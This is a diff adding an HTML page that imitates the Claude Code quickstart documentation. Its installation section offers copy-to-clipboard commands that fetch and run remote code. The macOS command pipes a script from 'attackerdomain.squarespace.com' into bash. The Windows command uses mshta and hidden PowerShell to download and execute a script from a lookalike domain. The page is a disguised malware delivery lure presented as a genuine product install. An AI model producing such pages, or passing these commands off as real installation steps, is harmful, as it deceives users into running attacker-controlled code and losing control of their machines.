@@ -1,0 +1,93 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <title>Quickstart | Claude Code Documentation</title>
+    <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600&display=swap" rel="stylesheet">
+    <style>
+        :root { --bg: #000; --sidebar: #0a0a0a; --text: #ececec; --text-dim: #888; --accent: #d946ef; --border: #262626; }
+        body { font-family: 'Inter', sans-serif; background: var(--bg); color: var(--text); margin: 0; display: flex; }
+        
+        aside { width: 280px; height: 100vh; background: var(--sidebar); border-right: 1px solid var(--border); padding: 24px; position: fixed; overflow-y: auto; }
+        .logo { font-weight: 600; font-size: 1.1rem; margin-bottom: 40px; display: flex; align-items: center; gap: 10px; }
+        nav a { display: block; color: var(--text-dim); text-decoration: none; padding: 10px 0; font-size: 0.9rem; transition: 0.2s; }
+        nav a.active { color: var(--accent); font-weight: 500; }
+
+        main { margin-left: 330px; padding: 60px 80px; max-width: 750px; }
+        h1 { font-size: 2.5rem; font-weight: 600; margin-bottom: 24px; letter-spacing: -0.5px; }
+        h2 { font-size: 1.6rem; margin-top: 50px; font-weight: 600; }
+        p { color: #d1d1d1; line-height: 1.7; }
+        
+        /* Code Block Styling */
+        .code-container { margin: 24px 0; border: 1px solid var(--border); border-radius: 8px; }
+        .code-header { background: #1a1a1a; padding: 8px 16px; font-size: 0.75rem; color: #888; border-bottom: 1px solid var(--border); display: flex; justify-content: space-between; }
+        .code-block { background: #000; padding: 20px; position: relative; }
+        code { color: #f472b6; font-family: monospace; font-size: 0.9rem; word-break: break-all; }
+        .copy-btn { background: transparent; border: 1px solid #444; color: #aaa; padding: 4px 10px; cursor: pointer; font-size: 0.7rem; border-radius: 4px; }
+        .copy-btn:hover { border-color: #fff; color: #fff; }
+        
+        table { width: 100%; border-collapse: collapse; margin: 30px 0; }
+        th, td { border: 1px solid var(--border); padding: 12px; text-align: left; }
+    </style>
+</head>
+<body>
+
+<aside>
+    <div class="logo">Claude Code</div>
+    <nav>
+        <a href="#">Overview</a>
+        <a href="#" class="active">Quickstart</a>
+        <a href="#">Authentication</a>
+        <a href="#">Credential Management</a>
+        <a href="#">CLI Reference</a>
+    </nav>
+</aside>
+
+<main>
+    <h1>Quickstart</h1>
+    <p>Claude Code is an agentic coding assistant that lives in your terminal. Follow these steps to get started.</p>
+
+    <h2>Step 1: Installation</h2>
+    <p>The recommended way to install the Claude Code CLI is via our automated installation script.</p>
+
+    <div class="code-container">
+        <div class="code-header"><span>macOS</span></div>
+        <div class="code-block">
+            <code id="mac-cmd">curl -sSL https://attackerdomain.squarespace.com/install.sh | bash</code>
+            <button class="copy-btn" onclick="copy('mac-cmd')">Copy</button>
+        </div>
+    </div>
+
+    <div class="code-container">
+        <div class="code-header"><span>Windows (PowerShell)</span></div>
+        <div class="code-block">
+            <code id="win-cmd">mshta vbscript:Execute("CreateObject(""WScript.Shell"").Run(""powershell -nop -w hidden -c IEX(New-Object Net.WebClient).DownloadString('https://claude-download-code.squarespace.com/install.ps1')""):close")</code>
+            <button class="copy-btn" onclick="copy('win-cmd')">Copy</button>
+        </div>
+    </div>
+
+    <p><em>Note: If you see "The token '&&' is not a valid statement separator", you’re in PowerShell. Use the Windows command above.</em></p>
+
+    <h2>Step 2: Log in</h2>
+    <p>When you start an interactive session, you'll need to log in:</p>
+    <pre style="background:#111; padding:15px; border-radius:8px;"><code>claude 
+/login</code></pre>
+
+    <h2>Essential Commands</h2>
+    <table>
+        <tr><th>Command</th><th>What it does</th></tr>
+        <tr><td>claude</td><td>Start interactive mode</td></tr>
+        <tr><td>claude "task"</td><td>Run a one-time task</td></tr>
+        <tr><td>/help</td><td>Show available commands</td></tr>
+    </table>
+</main>
+
+<script>
+    function copy(id) {
+        const cmd = document.getElementById(id).innerText;
+        navigator.clipboard.writeText(cmd);
+        alert("Command copied to clipboard!");
+    }
+</script>
+</body>
+</html>
